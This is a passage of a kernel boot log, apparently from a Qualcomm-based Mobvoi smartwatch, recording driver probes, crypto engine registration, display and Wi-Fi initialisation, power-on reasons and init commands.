+[-] PS| <5>[    4.485722][    T8] arm-smmu 59a0000.kgsl-smmu: 	5 context banks (0 stage-2 only)
+[-] PS| <5>[    4.485763][    T8] arm-smmu 59a0000.kgsl-smmu: 	Supported page sizes: 0x61311000
+[-] PS| <5>[    4.485769][    T8] arm-smmu 59a0000.kgsl-smmu: 	Stage-1: 48-bit VA -> 36-bit IPA
+[-] PS| <6>[    4.542293][  T183] 1610000.qcom,msm-eud: ttyEUD0 at MMIO 0x0 (irq = 19, base_baud = 0) is a EUD UART
+[-] PS| <6>[    4.557717][  T187] msm_sps_probe: sps:sps is ready
+[-] PS| <6>[    4.573003][  T180] input: slate-spi as /devices/platform/soc/soc:qcom,slate-events-bridge/input/input0
+[-] PS| <4>[    4.582373][  T195] usb_phy_generic soc:usb_nop_phy: supply vcc not found, using dummy regulator
+[-] PS| <4>[    4.582598][  T195] usb_phy_generic soc:usb_nop_phy: dummy supplies not allowed for exclusive requests
+[-] PS| <6>[    4.589908][  T189] qti,pmic-lpm 1c40000.qcom,spmi:qcom,pm5100@0:qti,pmic-lpm@7200: qti-pmic-lpm probe successful
+[-] PS| <3>[    4.598470][  T202] qcom,qpnp-power-on 1c40000.qcom,spmi:qcom,pm5100@0:pon_hlos@1300: IRQ pmic-wd-bark not found
+[-] PS| <6>[    4.598622][  T202] input: qpnp_pon as /devices/platform/soc/1c40000.qcom,spmi/spmi-0/0-00/1c40000.qcom,spmi:qcom,pm5100@0:pon_hlos@1300/input/input1
+[-] PS| <6>[    4.622608][  T172] monaco-debugcc soc:clock-controller@0: Registered debug measure clocks
+[-] PS| <3>[    4.679064][  T223] slatecom: is_slatecom_ready: driver not probed yet
+[-] PS| <6>[    4.801500][  T198] usbcore: registered new interface driver usb_ehset_test
+[-] PS| <6>[    4.933944][  T203] qcom-hv-haptics 1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000: haptics revision: HAP_CFG 0x3, HAP_PTN 0x3
+[-] PS| <3>[    4.935053][  T203] qcom-hv-haptics 1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000: in_boot = 1,rc_clk_cal = 1, auto_res_done = 1,cal_tlra_cl_sts=0x4fd
+[-] PS| <6>[    4.973149][  T203] input: qcom-hv-haptics as /devices/platform/soc/1c40000.qcom,spmi/spmi-0/0-00/1c40000.qcom,spmi:qcom,pm5100@0:qcom,hv-haptics@f000/input/input2
+[-] PS| <6>[    4.986970][  T205] gpi_dma 4a00000.qcom,gpi-dma: Adding to iommu group 2
+[-] PS| <6>[    5.068883][   T86] core_ctl: Creating CPU group 0
+[-] PS| <6>[    5.068905][   T86] core_ctl: Init CPU0 state
+[-] PS| <6>[    5.068910][   T86] core_ctl: Init CPU1 state
+[-] PS| <6>[    5.068914][   T86] core_ctl: Init CPU2 state
+[-] PS| <6>[    5.068918][   T86] core_ctl: Init CPU3 state
+[-] PS| <6>[    5.107604][  T205] i2c_geni 4a80000.i2c: Bus frequency is set to 400000Hz.
+[-] PS| <3>[    5.154272][  T191] Bad part number
+[-] PS| <6>[    5.154303][  T191] Info: adsprpc (2976): modprobe: fastrpc_get_cdsp_status: cdsp available with status: 1
+[-] PS| <6>[    5.154387][  T191] Info: adsprpc (2997): modprobe: fastrpc_lowest_capacity_corecount: lowest capacity core count: 4
+[-] PS| <6>[    5.154893][  T191] fastrpc soc:qcom,msm-adsprpc-mem: assigned reserved memory node adsp_region
+[-] PS| <6>[    5.155275][  T191] Info: adsprpc (8057): modprobe: init_secure_vmid_list: secure VMID = 22
+[-] PS| <6>[    5.155286][  T191] Info: adsprpc (8057): modprobe: init_secure_vmid_list: secure VMID = 37
+[-] PS| <6>[    5.163417][  T219] IPA framework init
+[-] PS| <6>[    5.179881][  T232]  cs_system_cfg: CoreSight Configuration manager initialised
+[-] PS| <6>[    5.221213][  T191] adsprpc: fastrpc_setup_service_locator: pdr_add_lookup enabled for avs/audio (audio_pdr_adsprpc, msm/adsp/audio_pd), DTSI (qcom,fastrpc-adsp-audio-pdr)
+[-] PS| <6>[    5.272201][  T191] adsprpc: fastrpc_setup_service_locator: pdr_add_lookup enabled for tms/servreg (sensors_pdr_adsprpc, msm/adsp/sensor_pd), DTSI (qcom,fastrpc-adsp-sensors-pdr)
+[-] PS| <6>[    5.275006][  T191] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb1: Adding to iommu group 3
+[-] PS| <4>[    5.299157][  T277] pmw5100_spmi_dlkm: loading out-of-tree module taints kernel.
+[-] PS| <6>[    5.411702][  T205] i2c_geni 4a80000.i2c: I2C probed
+[-] PS| <6>[    5.412223][  T231] coresight coresight-cti-cortex_m3: CTI initialized
+[-] PS| <6>[    5.412642][  T231] coresight coresight-cti-apss-cti0: CTI initialized
+[-] PS| <6>[    5.425603][  T205] i2c_geni 4a84000.i2c: Bus frequency is set to 400000Hz.
+[-] PS| <6>[    5.430042][  T191] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb2: Adding to iommu group 4
+[-] PS| <6>[    5.437455][  T231] coresight coresight-cti-apss-cti1: CTI initialized
+[-] PS| <6>[    5.437848][  T231] coresight coresight-cti-mss-q6: CTI initialized
+[-] PS| <6>[    5.438127][  T231] coresight coresight-cti-mapss: CTI initialized
+[-] PS| <6>[    5.438686][  T231] coresight coresight-cti-dlct-cti0: CTI initialized
+[-] PS| <6>[    5.439026][  T231] coresight coresight-cti-dlct-cti1: CTI initialized
+[-] PS| <6>[    5.439413][  T231] coresight coresight-cti-dlct-cti2: CTI initialized
+[-] PS| <6>[    5.439706][  T231] coresight coresight-cti-dlct-cti3: CTI initialized
+[-] PS| <6>[    5.440080][  T231] coresight coresight-cti0: CTI initialized
+[-] PS| <6>[    5.440353][  T231] coresight coresight-cti1: CTI initialized
+[-] PS| <6>[    5.441133][  T231] coresight coresight-cti2: CTI initialized
+[-] PS| <6>[    5.442391][  T231] coresight coresight-cti3: CTI initialized
+[-] PS| <6>[    5.443304][  T231] coresight coresight-cti4: CTI initialized
+[-] PS| <6>[    5.444086][  T231] coresight coresight-cti5: CTI initialized
+[-] PS| <6>[    5.445677][  T231] coresight coresight-cti6: CTI initialized
+[-] PS| <6>[    5.446128][  T231] coresight coresight-cti7: CTI initialized
+[-] PS| <6>[    5.446553][  T231] coresight coresight-cti8: CTI initialized
+[-] PS| <6>[    5.446954][  T231] coresight coresight-cti9: CTI initialized
+[-] PS| <6>[    5.447348][  T231] coresight coresight-cti10: CTI initialized
+[-] PS| <6>[    5.447751][  T231] coresight coresight-cti11: CTI initialized
+[-] PS| <6>[    5.448253][  T231] coresight coresight-cti12: CTI initialized
+[-] PS| <6>[    5.449766][  T231] coresight coresight-cti13: CTI initialized
+[-] PS| <6>[    5.450438][  T231] coresight coresight-cti14: CTI initialized
+[-] PS| <6>[    5.457233][  T231] coresight coresight-cti15: CTI initialized
+[-] PS| <6>[    5.473647][  T205] i2c_geni 4a84000.i2c: I2C probed
+[-] PS| <3>[    5.481128][  T222] slate_dt_parse_gpio: ap2slate-miss-gpio : 504
+[-] PS| <6>[    5.481226][  T222] irq: IRQ161: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <6>[    5.481771][  T191] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb3: Adding to iommu group 5
+[-] PS| <6>[    5.510817][  T205] modprobe (205) used greatest stack depth: 10128 bytes left
+[-] PS| <4>[    5.511056][  T222] genirq: irq_chip msmgpio did not update eff. affinity mask of irq 161
+[-] PS| <6>[    5.511389][  T222] remoteproc remoteproc0: soc:qcom,rproc-slate is available
+[-] PS| <6>[    5.511949][  T191] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb4: Adding to iommu group 6
+[-] PS| <6>[    5.577254][  T249] qcrypto 1b20000.qcrypto: Adding to iommu group 7
+[-] PS| <6>[    5.582090][  T191] fastrpc soc:qcom,msm_fastrpc:qcom,msm_fastrpc_compute_cb5: Adding to iommu group 8
+[-] PS| <6>[    5.614293][  T236] coresight-remote-etm soc:audio_etm0: Remote ETM initialized
+[-] PS| <6>[    5.615033][  T236] coresight-remote-etm soc:modem_etm0: Remote ETM initialized
+[-] PS| <6>[    5.642523][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for lpass
+[-] PS| <6>[    5.642548][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for mpss
+[-] PS| <6>[    5.642560][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for dsps
+[-] PS| <6>[    5.650788][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for cdsp
+[-] PS| <6>[    5.650833][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for cdsp1
+[-] PS| <6>[    5.650845][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for gpdsp0
+[-] PS| <6>[    5.650857][  T191] adsprpc: fastrpc_device_init: SSR notifier registered for gpdsp1
+[-] PS| <6>[    5.698108][  T249] QCE50: __qce_get_device_tree_data: CE operating frequency is not defined, setting to default 100MHZ
+[-] PS| <6>[    5.698646][  T249] qcrypto 1b20000.qcrypto: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    5.699057][  T249] sps_register_bam_device: sps:BAM 0x0000000001b04000 is registered
+[-] PS| <6>[    5.699214][  T249] sps_bam_enable: sps:BAM 0x0000000001b04000 (va:0x0000000000000000) enabled: ver:0x27, number of pipes:16
+[-] PS| <6>[    5.699410][  T249] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <6>[    5.721793][  T243] QSEECOM: qseecom_init_control: qseecom.qsee_version = 0x1402000
+[-] PS| <6>[    5.721870][  T243] qseecom 61800000.qseecom: assigned reserved memory node qseecom_region
+[-] PS| <4>[    5.721895][  T243] QSEECOM: qseecom_retrieve_ce_data: Device does not support PFE
+[-] PS| <6>[    5.736289][  T249] qcrypto 1b20000.qcrypto: qcrypto-ecb-aes
+[-] PS| <6>[    5.736333][  T249] qcrypto 1b20000.qcrypto: qcrypto-cbc-aes
+[-] PS| <6>[    5.736345][  T249] qcrypto 1b20000.qcrypto: qcrypto-ctr-aes
+[-] PS| <6>[    5.736355][  T249] qcrypto 1b20000.qcrypto: qcrypto-ecb-des
+[-] PS| <6>[    5.736365][  T249] qcrypto 1b20000.qcrypto: qcrypto-cbc-des
+[-] PS| <6>[    5.736375][  T249] qcrypto 1b20000.qcrypto: qcrypto-ecb-3des
+[-] PS| <6>[    5.736386][  T249] qcrypto 1b20000.qcrypto: qcrypto-cbc-3des
+[-] PS| <6>[    5.736398][  T249] qcrypto 1b20000.qcrypto: qcrypto-xts-aes
+[-] PS| <6>[    5.736410][  T249] qcrypto 1b20000.qcrypto: qcrypto-sha1
+[-] PS| <6>[    5.736495][  T249] qcrypto 1b20000.qcrypto: qcrypto-sha256
+[-] PS| <6>[    5.736509][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-aes
+[-] PS| <6>[    5.736521][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-des
+[-] PS| <6>[    5.736532][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha1-cbc-3des
+[-] PS| <6>[    5.736543][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-aes
+[-] PS| <6>[    5.736555][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-des
+[-] PS| <6>[    5.736567][  T249] qcrypto 1b20000.qcrypto: qcrypto-aead-hmac-sha256-cbc-3des
+[-] PS| <6>[    5.736578][  T249] qcrypto 1b20000.qcrypto: qcrypto-hmac-sha1
+[-] PS| <6>[    5.736604][  T249] qcrypto 1b20000.qcrypto: qcrypto-hmac-sha256
+[-] PS| <6>[    5.736616][  T249] qcrypto 1b20000.qcrypto: qcrypto-aes-ccm
+[-] PS| <6>[    5.736627][  T249] qcrypto 1b20000.qcrypto: qcrypto-rfc4309-aes-ccm
+[-] PS| <6>[    5.765576][  T234] coresight-csr 8001000.csr: CSR initialized: coresight-csr
+[-] PS| <6>[    5.765878][  T234] coresight-csr 8a03000.csr: CSR initialized: coresight-swao-csr
+[-] PS| <6>[    5.799232][  T248] qce 1b20000.qcedev: Adding to iommu group 9
+[-] PS| <6>[    5.840933][  T240] slate_mobvoi_rpc:slate_mobvoi_rpc_probe success
+[-] PS| <6>[    5.854555][  T273] remoteproc remoteproc1: ab00000.remoteproc-adsp is available
+[-] PS| <4>[    5.861061][  T248] qcedev_probe_device: No icc avg BW set, using default
+[-] PS| <4>[    5.861079][  T248] qcedev_probe_device: No icc peak BW set, using default
+[-] PS| <6>[    5.880954][  T248] qce 1b20000.qcedev: QTI Crypto 5.6.0 device found @0x1b20000
+[-] PS| <6>[    5.881238][  T248] QCE50: qce_sps_init:  QTI MSM CE-BAM at 0x0000000001b04000 irq 16
+[-] PS| <3>[    5.893628][  T240] bt541_ts_device[bt541_ts_init     : 4583] [TSP]: bt541_ts_init
+[-] PS| <6>[    5.898298][  T338] cnss_plat: CNSS Platform IPC QMI Service is started
+[-] PS| <6>[    5.905382][  T248] qce 1b20000.qcedev:qcom_cedev_ns_cb: Adding to iommu group 10
+[-] PS| <6>[    5.925868][  T240] irq: IRQ167: trimming hierarchy from :soc:interrupt-controller@f200000-1
+[-] PS| <3>[    5.925941][  T240] bt541_ts_probe_dt: x_resolution :465, y_resolution :465, page_size :128, orientation :0, gpio_int :413, vcc_en :0
+[-] PS| <6>[    5.927274][  T240] bt541_ts_device 1-0020: [TSP] bt541_power_control, 2
+[-] PS| <6>[    5.927274][  T240] 
+[-] PS| <6>[    5.927296][  T240] bt541_ts_device 1-0020: bt541_power_control: POWER_ON_SEQUENCE!
+[-] PS| <6>[    5.928862][  T240] bt541_ts_device 1-0020: zinitix_hw_reset: on = 1, gpio_reset = 412
+[-] PS| <6>[    5.934251][  T248] qce 1b20000.qcedev:qcom_cedev_s_cb: Adding to iommu group 11
+[-] PS| <3>[    5.985963][  T259] (NULL device *): msm_gsi_probe:5903 No MSIs configured
+[-] PS| <6>[    5.986442][  T273] remoteproc remoteproc2: 6080000.remoteproc-mss is available
+[-] PS| <4>[    6.014530][  T268] 
+[-] PS| <4>[    6.014545][  T268] **********************************************************
+[-] PS| <4>[    6.014557][  T268] **   NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE   **
+[-] PS| <4>[    6.014561][  T268] **                                                      **
+[-] PS| <4>[    6.014565][  T268] ** trace_printk() being used. Allocating extra memory.  **
+[-] PS| <4>[    6.014569][  T268] **                                                      **
+[-] PS| <4>[    6.014573][  T268] ** This means that this is a DEBUG kernel and it is     **
+[-] PS| <4>[    6.014577][  T268] ** unsafe for production use.                           **
+[-] PS| <4>[    6.014581][  T268] **                                                      **
+[-] PS| <4>[    6.014585][  T268] ** If you see this message and you are not debugging    **
+[-] PS| <4>[    6.014589][  T268] ** the kernel, report this immediately to your vendor!  **
+[-] PS| <4>[    6.014592][  T268] **                                                      **
+[-] PS| <4>[    6.014596][  T268] **   NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE NOTICE   **
+[-] PS| <4>[    6.014599][  T268] **********************************************************
+[-] PS| <6>[    6.017454][  T281] audio_notifier_reg_service: service SSR_COMPANION_CHIP is in use
+[-] PS| <3>[    6.018813][  T268] spf_core_platform_driver_probe
+[-] PS| <6>[    6.068600][  T293] mpm_hr_counter: can't find DT node
+[-] PS| <6>[    6.068633][  T293] KPI: Bootloader start count = 78436
+[-] PS| <6>[    6.068638][  T293] KPI: Bootloader end count = 103839
+[-] PS| <6>[    6.068643][  T293] KPI: Bootloader load kernel count = 5742
+[-] PS| <6>[    6.068648][  T293] KPI: Kernel MPM timestamp = 309933
+[-] PS| <6>[    6.068652][  T293] KPI: Kernel MPM Clock frequency = 32768
+[-] PS| <6>[    6.075409][  T295] bt_dt_parse_vreg_info: qcom,bt-vdd-pa is not provided in device tree
+[-] PS| <4>[    6.075433][  T295] bt-reset-gpio not provided in devicetree
+[-] PS| <3>[    6.075442][  T295] bt_power_populate_dt_pinfo: wl-reset-gpio not provided in device tree
+[-] PS| <4>[    6.075462][  T295] bt-sw-ctrl-gpio not provided in devicetree
+[-] PS| <4>[    6.075470][  T295] bt-debug-gpio not provided in devicetree
+[-] PS| <4>[    6.075478][  T295] xo-clk-gpio not provided in devicetree
+[-] PS| <3>[    6.075482][  T295] bt_dt_parse_clk_info: clocks is not provided in device tree
+[-] PS| <4>[    6.075489][  T295] bt_power_populate_dt_pinfo: clock not provided in device tree
+[-] PS| <3>[    6.075713][  T295] btpower_aop_mbox_init: failed to get mbox channel
+[-] PS| <4>[    6.102634][  T294] qcom_slim_ngd_runtime_resume QMI handle is NULL
+[-] PS| <6>[    6.102681][  T294] btfm_slim_probe: name = 217:221:1:0   
+[-] PS| <6>[    6.102688][  T294] btfm_slim_probe: name = btfmslim_slave
+[-] PS| <3>[    6.102692][  T294] btfm_slim_probe: is_laddr_valid is true
+[-] PS| <3>[    6.102820][  T294] btfmslim-driver btfmslim_slave: 
+[-] PS| <6>[    6.266016][  T313] coresight coresight-stm: STM32 initialized
+[-] PS| <3>[    6.555184][  T307] msm_hang_detect_probe: Missing cluster-id.
+[-] PS| <6>[    6.558398][  T306] CLD80211: Initializing
+[-] PS| <6>[    6.558574][  T308] coresight-dummy soc:modem_rfxe: Dummy device initialized
+[-] PS| <6>[    6.559102][  T308] coresight-dummy soc:snoc: Dummy device initialized
+[-] PS| <6>[    6.559390][  T308] coresight-dummy soc:tpdm@8a26000: Dummy device initialized
+[-] PS| <6>[    6.559614][  T308] coresight-dummy soc:tpdm@899c000: Dummy device initialized
+[-] PS| <5>[    6.604060][  T264] cfg80211: Loading compiled-in X.509 certificates for regulatory database
+[-] PS| <6>[    6.611703][  T262] icnss2 c800000.qcom,icnss: Adding to iommu group 12
+[-] PS| <3>[    6.636062][  T264] cfg80211: Problem loading in-kernel X.509 certificate (-13)
+[-] PS| <4>[    6.636246][  T338] platform regulatory.0: Direct firmware load for regulatory.db failed with error -2
+[-] PS| <4>[    6.636260][  T338] platform regulatory.0: Falling back to sysfs fallback for: regulatory.db
+[-] PS| <6>[    6.646595][  T239] msmdrm_smmu soc:qcom,smmu_sde_unsec_cb: Adding to iommu group 13
+[-] PS| <6>[    6.647087][  T262] icnss2: Recursive recovery allowed for WLAN
+[-] PS| <6>[    6.647107][  T262] cnss_prealloc: assign cnss pool for device id 0xabcd
+[-] PS| <6>[    6.647205][  T262] cnss_prealloc: created mempool cnss-pool-8k of min size 2 * 8192
+[-] PS| <6>[    6.647319][  T262] cnss_prealloc: created mempool cnss-pool-16k of min size 10 * 16384
+[-] PS| <6>[    6.647464][  T262] cnss_prealloc: created mempool cnss-pool-32k of min size 8 * 32768
+[-] PS| <6>[    6.647604][  T262] cnss_prealloc: created mempool cnss-pool-64k of min size 4 * 65536
+[-] PS| <6>[    6.647744][  T262] cnss_prealloc: created mempool cnss-pool-128k of min size 2 * 131072
+[-] PS| <3>[    6.648619][  T262] icnss2: SLATE rfa is enabled
+[-] PS| <6>[    6.693292][  T239] [drm] probing device qcom,smmu_sde_unsec
+[-] PS| <6>[    6.693316][  T239] [drm] Created domain mdp_ns, secure=0
+[-] PS| <6>[    6.694021][  T239] msmdrm_smmu soc:qcom,smmu_sde_sec_cb: Adding to iommu group 14
+[-] PS| <6>[    6.701261][  T262] icnss2: PDR registration happened
+[-] PS| <6>[    6.701821][  T262] icnss2: Platform driver probed successfully
+[-] PS| <6>[    6.714895][  T239] [drm] probing device qcom,smmu_sde_sec
+[-] PS| <6>[    6.714915][  T239] [drm] Created domain mdp_s, secure=1
+[-] PS| <6>[    6.717650][  T239] [drm:sde_dbg_init:2672] evtlog_status: enable:11, panic:1, dump:2
+[-] PS| <4>[    6.722866][  T239] dsi_phy 5e94400.qcom,mdss_dsi_phy0: supply gdsc not found, using dummy regulator
+[-] PS| <6>[    6.723282][  T239] [drm:dsi_pll_init [msm_drm]] [msm-dsi-info]: DSI_PLL_0: DSI pll label = dsi_pll_5nm
+[-] PS| <6>[    6.725037][  T239] [drm:dsi_pll_init [msm_drm]] [msm-dsi-info]: DSI_PLL_0: PLL SSC enabled
+[-] PS| <6>[    6.726663][  T239] dsi_pll_init: PLL base=000000003c8efe25
+[-] PS| <6>[    6.727370][  T239] [drm:dsi_pll_clock_register_5nm [msm_drm]] [msm-dsi-info]: DSI_PLL_0: Registered clocks successfully
+[-] PS| <6>[    6.876833][  T239] [drm:dsi_phy_driver_probe [msm_drm]] [msm-dsi-info]: DSI_0: Probe successful
+[-] PS| <4>[    6.880279][  T239] drm_dsi_ctrl 5e94000.qcom,mdss_dsi0_ctrl: supply refgen not found, using dummy regulator
+[-] PS| <6>[    6.949008][  T239] [drm:dsi_ctrl_dev_probe [msm_drm]] [msm-dsi-info]: dsi-ctrl-0: Probe successful
+[-] PS| <6>[    7.057361][  T373] msm_geni_serial 4a94000.qcom,qup_uart: Wakeup byte 0xfd
+[-] PS| <6>[    7.106855][  T388] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.106887][  T388] PMIC PON log: Reset Type: HARD_RESET
+[-] PS| <6>[    7.106920][  T388] PMIC PON log: PON Trigger: HARD_RESET
+[-] PS| <6>[    7.106937][  T388] PMIC PON log: PON Trigger: USB_CHARGER
+[-] PS| <6>[    7.107007][  T388] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.107024][  T388] PMIC PON log: Reset Type: HARD_RESET
+[-] PS| <6>[    7.107056][  T388] PMIC PON log: PON Trigger: HARD_RESET
+[-] PS| <6>[    7.107073][  T388] PMIC PON log: PON Trigger: USB_CHARGER
+[-] PS| <6>[    7.107142][  T388] PMIC PON log: Reset Trigger: PS_HOLD
+[-] PS| <6>[    7.107160][  T388] PMIC PON log: Reset Type: HARD_RESET
+[-] PS| <6>[    7.107193][  T388] PMIC PON log: PON Trigger: HARD_RESET
+[-] PS| <6>[    7.107210][  T388] PMIC PON log: PON Trigger: USB_CHARGER
+[-] PS| <6>[    7.165024][  T378] msm_sharedmem: msm_sharedmem_probe: Device created for client 'rmtfs'
+[-] PS| <6>[    7.174921][  T373] msm_geni_serial 4a94000.qcom,qup_uart: Serial port0 added.FifoSize 64 is_console0
+[-] PS| <6>[    7.183473][  T301] slatecom_dev:slate_daemon_probe success
+[-] PS| <6>[    7.183552][  T301] slatecom_dev:subsys registration for id = 0, ssr domain = slatefw
+[-] PS| <6>[    7.183560][  T301] slatecom_dev:subsys registration for id = 1, ssr domain = mpss
+[-] PS| <6>[    7.183566][  T301] slatecom_dev:subsys registration for id = 2, ssr domain = lpass
+[-] PS| <6>[    7.184429][  T301] input: gpio-keys as /devices/platform/soc/soc:gpio_keys/input/input4
+[-] PS| <6>[    7.186756][  T373] msm_geni_serial 4a94000.qcom,qup_uart: gsi_mode:0
+[-] PS| <6>[    7.186784][  T373] 4a94000.qcom,qup_uart: ttyHS0 at MMIO 0x4a94000 (irq = 154, base_baud = 0) is a MSM
+[-] PS| <3>[    7.221707][  T301] OF: graph: no port node found in /soc/qcom,dsi-display-primary
+[-] PS| <6>[    7.247733][  T301] [drm:dsi_display_bind [msm_drm]] [msm-dsi-info]: Successfully bind display panel 'qcom,mdss_dsi_rm69090_amoled_178_cmd '
+[-] PS| <6>[    7.248569][  T301] msm_drm 5e00000.qcom,mdss_mdp: bound soc:qcom,dsi-display-primary (ops dsi_display_comp_ops [msm_drm])
+[-] PS| <6>[    7.249530][  T301] msm_drm 5e00000.qcom,mdss_mdp: bound soc:qcom,smmu_sde_unsec_cb (ops msm_smmu_comp_ops [msm_drm])
+[-] PS| <6>[    7.250385][  T301] [drm] mapped mdp address space @0000000000000000
+[-] PS| <6>[    7.253093][  T301] [drm:_sde_lm_noise_parse_dt:2834] noise: prop doesnt exist 0 0
+[-] PS| <3>[    7.253366][  T301] [drm:_sde_vbif_populate_qos_parsing:3651] [sde error]invalid qos table for client:0, prop:9
+[-] PS| <6>[    7.253423][  T301] [drm:_sde_kms_hw_init_blocks:4922] sde hardware revision:0x60080000
+[-] PS| <6>[    7.257303][  T301] [drm:dsi_panel_get_mode [msm_drm]] [msm-dsi-info]: default topology: lm: 1 comp_enc:0 intf: 1
+[-] PS| <6>[    7.314300][  T380] msm_vidc_v4l2 5a00000.qcom,vidc:non_secure_cb: Adding to iommu group 15
+[-] PS| <6>[    7.316147][  T301] [drm] cont_splash enabled in 1 of 1 display(s)
+[-] PS| <6>[    7.316369][  T301] [drm:dsi_ctrl_isr_configure [msm_drm]] [msm-dsi-info]: dsi-ctrl-0: IRQ 174 registered
+[-] PS| <6>[    7.319096][  T301] [drm] Initialized msm_drm 1.4.0 20130625 for 5e00000.qcom,mdss_mdp on minor 0
+[-] PS| <5>[    7.320234][   T54] audit: type=1400 audit(3044982.631:5): avc:  denied  { sys_admin } for  pid=301 comm="kworker/u8:3" capability=21  scontext=u:r:kernel:s0 tcontext=u:r:kernel:s0 tclass=capability permissive=0
+[-] PS| <6>[    7.326128][  T380] msm_vidc_v4l2 5a00000.qcom,vidc:secure_bitstream_cb: Adding to iommu group 16
+[-] PS| <6>[    7.330154][  T380] msm_vidc_v4l2 5a00000.qcom,vidc:secure_pixel_cb: Adding to iommu group 17
+[-] PS| <6>[    7.346189][  T380] msm_vidc_v4l2 5a00000.qcom,vidc:secure_non_pixel_cb: Adding to iommu group 18
+[-] PS| <6>[    7.363450][  T380] disp_cc-monaco 5f00000.clock-controller: sync-state
+[-] PS| <6>[    7.378662][  T446] DATARMNET7eb0fa5c8f(): rmnet_wlan initializing
+[-] PS| <6>[    7.378718][  T446] DATARMNET7eb0fa5c8f(): rmnet_wlan_set_hooks set
+[-] PS| <14>[    7.385580][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/foreground/cpus' action=init (/system/etc/init/hw/init.rc:362) took 97ms and succeeded
+[-] PS| <14>[    7.457205][    T1] init: Command 'copy /dev/cpuset/cpus /dev/cpuset/background/cpus' action=init (/system/etc/init/hw/init.rc:365) took 69ms and succeeded
+[-] PS| <6>[    7.554451][  T362] RNDIS_IPA module is loaded.
+[-] PS| <14>[    7.581354][    T1] init: Command 'copy /dev/cpuset/mems /dev/cpuset/restricted/mems' action=init (/system/etc/init/hw/init.rc:378) took 61ms and succeeded
+[-] PS| <14>[    7.650011][    T1] init: Command 'mkdir /dev/cpuset/camera-daemon' action=init (/system/etc/init/hw/init.rc:385) took 65ms and succeeded
+[-] PS| <14>[    7.789056][    T1] init: Command 'chown system system /proc/pressure/memory' action=init (/system/etc/init/hw/init.rc:431) took 56ms and succeeded
+[-] PS| <3>[    7.845306][  T436] OTG irq (-22) / gpio (-22) not defined
+[-] PS| <3>[    7.846060][  T436] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: cp_parallel_mode channel unavailable, -19
+[-] PS| <3>[    7.846088][  T436] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <6>[    7.865537][  T436] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <6>[    7.865583][  T436] REMOTE-FG: remote_bms_init: smblite remote-fg registered - battery detected:5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022
+[-] PS| <3>[    7.936312][  T436] mobvoi disable hvdcp detect
+[-] PS| <3>[    7.989260][  T329] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: resistance_id channel unavailable, -19
+[-] PS| <3>[    7.989299][  T329] qcom,qpnp-smblite 1c40000.qcom,spmi:qcom,pm5100@0:qcom,qpnp-smblite: Failed to get channels, -19
+[-] PS| <3>[    7.989562][  T329] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[    7.989582][  T329] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <6>[    7.989788][  T329] of_batterydata_get_best_profile: 5821929_MOBVOI_URANUS_HIGHPOWER_628MAH_PMW5100_AVERAGED_MASTERSLAVE_MAY23TH2022 found
+[-] PS| <3>[    7.989842][  T329] PM5100_charger: jeita_update_work: Couldn't get Soft Jeita hysteresis thresholds rc=-22
+[-] PS| <3>[    7.989955][  T244] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[    8.023706][  T362] IPA clients manager init
+[-] PS| <6>[    8.023727][  T362] ipa_usb driver init
+[-] PS| <6>[    8.042307][  T425] cpuidle: using governor qcom-cpu-lpm
+[-] PS| <4>[    8.044725][  T264] qca_cld3_wlan: no symbol version for register_cld_cmd_cb
+[-] PS| <6>[    8.066523][  T462] entry slate_fstream_bridge_init
+[-] PS| <14>[    8.114480][    T1] init: Command 'mount pstore pstore /sys/fs/pstore nodev noexec nosuid' action=init (/system/etc/init/hw/init.rc:451) took 83ms and succeeded
+[-] PS| <6>[    8.129044][  T362] ipa_usb registered successfully
+[-] PS| <6>[    8.129063][  T362] exit: IPA_USB init success!
+[-] PS| <6>[    8.129068][  T362] ipa_wdi3 registered successfully
+[-] PS| <6>[    8.129073][  T362] ipa_gsb registered successfully
+[-] PS| <6>[    8.129077][  T362] ipa_uc_offload registered successfully
+[-] PS| <6>[    8.129081][  T362] ipa_mhi registered successfully
+[-] PS| <6>[    8.129085][  T362] ipa_wigig registered successfully
+[-] PS| <6>[    8.129090][  T362] ipa_eth registered successfully
